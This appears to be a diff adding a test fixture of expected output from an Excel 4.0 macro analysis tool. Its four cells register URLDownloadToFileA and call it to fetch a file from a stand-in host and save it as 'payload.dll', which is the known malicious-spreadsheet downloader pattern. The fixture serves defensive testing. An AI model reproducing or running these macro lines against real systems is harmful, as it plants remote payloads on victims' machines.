@@ -1,0 +1,9 @@
+name: register-alias
+format: xls
+status: ok
+line_count: 4
+output:
+CELL:A1        , HostAction          , REGISTER("URLMon","URLDownloadToFileA","JJCCBB","DL",,1,9)
+CELL:A2        , HostAction          , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://example.test/a","..\payload.dll",0,0)
+CELL:A3        , FullEvaluation      , SET.NAME(__xlmacro_pass,true)
+CELL:A4        , End                 , HALT()
